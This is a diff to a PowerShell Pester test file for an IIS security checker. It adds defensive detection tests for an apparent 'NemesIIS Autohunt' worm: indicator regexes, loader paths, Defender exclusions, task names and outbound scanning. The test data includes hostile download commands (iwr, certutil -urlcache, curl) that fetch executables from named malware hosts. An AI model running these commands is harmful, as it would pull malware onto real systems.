@@ -13,7 +13,12 @@ BeforeAll {
     foreach ($n in @('rxBreakout', 'rxCarrier', 'rxHuntressPath', 'rxExchCert', 'rxReadback', 'rxCookieless', 'rxTravRaw', 'rxTravDec')) {
         Set-Variable -Scope Script -Name $n -Value (Get-VariableAssignmentValue $p.Ast $n)
     }
-    foreach ($fn in @('Get-SystemWebFixedBuild', 'Get-CompiledRecordRule', 'Test-DefenderLogFileOnly', 'Get-RequestRule', 'Get-CompileLanguage')) {
+    # v2.1: worm patterns and helpers.
+    foreach ($n in @('rxWormIndicator', 'rxWormLoaderName', 'rxWormTaskName', 'rxDefenderRelevant')) {
+        Set-Variable -Scope Script -Name $n -Value (Get-VariableAssignmentValue $p.Ast $n)
+    }
+    foreach ($fn in @('Get-SystemWebFixedBuild', 'Get-CompiledRecordRule', 'Test-DefenderLogFileOnly', 'Get-RequestRule', 'Get-CompileLanguage',
+            'Get-WormLoaderTier', 'Get-WormExclusionTier', 'Get-ExclusionChangeItem', 'Test-PublicAddress', 'Get-OutboundWebFanout')) {
         . ([scriptblock]::Create((Get-FunctionDefinitionText $p.Ast $fn)))
     }
     function U([int]$code) { return [string][char]$code }
@@ -161,4 +166,97 @@ Describe 'HTTPERR request rules (Get-RequestRule, v1.17)' {
 Describe 'Compilation language (Get-CompileLanguage, v1.17, information only)' {
     It 'reads defaultLanguage from the compilation element' { Get-CompileLanguage '<configuration><system.web><compilation debug="false" defaultLanguage="c#"/></system.web></configuration>' | Should -BeExactly 'c#' }
     It 'ignores a commented-out compilation element' { Get-CompileLanguage '<system.web><!-- <compilation defaultLanguage="vb"/> --><compilation debug="false"/></system.web>' | Should -BeExactly '' }
+}
+
+Describe 'NemesIIS Autohunt worm checks (v2.1)' {
+    It 'worm indicator: <Text> -> <Expected>' -TestCases @(
+        @{ Text = 'powershell -c "iwr http://i.jiancai008.com/sys/iis.exe -OutFile C:\Windows\Temp\iis.exe"'; Expected = $true }
+        @{ Text = 'certutil -urlcache -f http://x.trustx.cc/sys/iis.exe a.exe'; Expected = $true }
+        @{ Text = 'curl http://i.zhzy999.net/sys/sihosts.exe'; Expected = $true }
+        @{ Text = 'POST /iispost.php'; Expected = $true }
+        @{ Text = 'User-Agent: autohunt/1.0'; Expected = $true }
+        @{ Text = 'http://i.vietnam852.com:88/'; Expected = $true }
+        @{ Text = 'C:\Windows\System32\inetsrv\iisreset.exe /noforce'; Expected = $false }
+        @{ Text = 'autohunter.exe'; Expected = $false }
+        @{ Text = 'Get-Website | Select-Object name'; Expected = $false }
+    ) {
+        param($Text, $Expected)
+        ($Text -match $script:rxWormIndicator) | Should -Be $Expected
+    }
+    It 'loader tier: <Path> -> "<Expected>"' -TestCases @(
+        @{ Path = 'C:\Windows\Temp\iis.exe'; Expected = 'Suspicious' }
+        @{ Path = 'C:\inetpub\wwwroot\iisadmin.exe'; Expected = 'Suspicious' }
+        @{ Path = 'C:\ProgramData\x\iisadmin.exe.exe'; Expected = 'Suspicious' }
+        @{ Path = 'C:\Users\Public\dll.exe'; Expected = 'Suspicious' }
+        @{ Path = 'C:\ProgramData\dllhost.exe'; Expected = 'Suspicious' }
+        @{ Path = 'C:\Windows\System32\dllhost.exe'; Expected = '' }
+        @{ Path = 'C:\WINDOWS\SysWOW64\dllhost.exe'; Expected = '' }
+        @{ Path = '"C:\Windows\system32\dllhost.exe"'; Expected = '' }
+        @{ Path = 'dllhost.exe'; Expected = '' }
+        @{ Path = 'C:\Windows\System32\inetsrv\iisreset.exe'; Expected = '' }
+        @{ Path = 'C:\Windows\System32\inetsrv\w3wp.exe'; Expected = '' }
+        @{ Path = ''; Expected = '' }
+    ) {
+        param($Path, $Expected)
+        Get-WormLoaderTier $Path | Should -BeExactly $Expected
+    }
+    It 'exclusion tier: <Value> -> "<Expected>"' -TestCases @(
+        @{ Value = 'iis.exe'; Expected = 'Strong' }
+        @{ Value = 'C:\ProgramData\Microsoft\iisadmin.exe'; Expected = 'Strong' }
+        @{ Value = 'dll.exe'; Expected = 'Strong' }
+        @{ Value = 'C:\Users\Public\dllhost.exe'; Expected = 'Strong' }
+        @{ Value = 'dllhost.exe'; Expected = 'Suspicious' }
+        @{ Value = 'C:\Windows\System32\dllhost.exe'; Expected = 'Suspicious' }
+        @{ Value = 'C:\Program Files\Microsoft\Exchange Server\V15'; Expected = '' }
+        @{ Value = 'w3wp.exe'; Expected = '' }
+        @{ Value = 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Temporary ASP.NET Files'; Expected = '' }
+    ) {
+        param($Value, $Expected)
+        Get-WormExclusionTier $Value | Should -BeExactly $Expected
+    }
+    It 'task name <Name> -> <Expected>' -TestCases @(
+        @{ Name = 'WinDefUpd'; Expected = $true }, @{ Name = 'WinDefUpdBoot'; Expected = $true }, @{ Name = 'windefupd'; Expected = $true }
+        @{ Name = 'Windows Defender Scheduled Scan'; Expected = $false }, @{ Name = 'WinDefUpdate'; Expected = $false }
+    ) {
+        param($Name, $Expected)
+        ($Name -match $script:rxWormTaskName) | Should -Be $Expected
+    }
+    It 'Defender name <Name> is Strong: <Expected>' -TestCases @(
+        @{ Name = 'Name: Worm:Win32/IISNemes.A'; Expected = $true }
+        @{ Name = 'Name: Trojan:Win64/Convagent.DA!MTB'; Expected = $true }
+        @{ Name = 'Name: Trojan:Win64/Convagent.DB!MTB'; Expected = $true }
+        @{ Name = 'Name: Trojan:Win32/Wacatac.B!ml'; Expected = $false }
+        @{ Name = 'Name: Trojan:Win64/Convagent.DAB'; Expected = $false }
+    ) {
+        param($Name, $Expected)
+        ($Name -match $script:rxDefenderRelevant) | Should -Be $Expected
+    }
+    It 'reads the excluded items from a 5007 message' {
+        $m = "Microsoft Defender Antivirus Configuration has changed. If this is an unexpected event you should review the settings as this may be the result of malware.`r`n`tOld value: `r`n`tNew value: HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions\Processes\iis.exe = 0x0"
+        @(Get-ExclusionChangeItem $m) | Should -Be @('iis.exe')
+        $m2 = "New value: HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths\C:\ProgramData\x = 0x0"
+        @(Get-ExclusionChangeItem $m2) | Should -Be @('C:\ProgramData\x')
+    }
+    It 'public address <A> -> <Expected>' -TestCases @(
+        @{ A = '8.8.8.8'; Expected = $true }, @{ A = '2606:4700::1111'; Expected = $true }, @{ A = '10.1.2.3'; Expected = $false }
+        @{ A = '172.20.0.1'; Expected = $false }, @{ A = '192.168.5.242'; Expected = $false }, @{ A = '127.0.0.1'; Expected = $false }
+        @{ A = '169.254.1.1'; Expected = $false }, @{ A = '100.64.0.1'; Expected = $false }, @{ A = '::1'; Expected = $false }
+        @{ A = 'fe80::1'; Expected = $false }, @{ A = 'fd00::1'; Expected = $false }, @{ A = '0.0.0.0'; Expected = $false }, @{ A = '::ffff:10.0.0.1'; Expected = $false }
+    ) {
+        param($A, $Expected)
+        Test-PublicAddress $A | Should -Be $Expected
+    }
+    It 'counts distinct public addresses per process on ports 80 and 443 only' {
+        $c = [System.Collections.Generic.List[object]]::new()
+        foreach ($i in 1..120) { $c.Add([pscustomobject]@{ RemoteAddress = "45.33.$([int]($i / 200)).$($i % 200 + 1)"; RemotePort = 80; State = 'SynSent'; OwningProcess = 4242 }) }
+        foreach ($i in 1..30) { $c.Add([pscustomobject]@{ RemoteAddress = "52.1.1.$i"; RemotePort = 443; State = 'Established'; OwningProcess = 777 }) }
+        $c.Add([pscustomobject]@{ RemoteAddress = '52.1.1.1'; RemotePort = 443; State = 'Established'; OwningProcess = 777 })
+        $c.Add([pscustomobject]@{ RemoteAddress = '10.0.0.5'; RemotePort = 443; State = 'Established'; OwningProcess = 777 })
+        $c.Add([pscustomobject]@{ RemoteAddress = '52.9.9.9'; RemotePort = 8443; State = 'Established'; OwningProcess = 777 })
+        $c.Add([pscustomobject]@{ RemoteAddress = '52.9.9.8'; RemotePort = 443; State = 'TimeWait'; OwningProcess = 777 })
+        $r = @(Get-OutboundWebFanout $c 100)
+        $r.Count | Should -Be 2
+        $r[0].Pid | Should -Be 4242; $r[0].Addresses | Should -Be 120; $r[0].Scanning | Should -BeTrue
+        $r[1].Pid | Should -Be 777; $r[1].Addresses | Should -Be 30; $r[1].Scanning | Should -BeFalse
+    }
 }
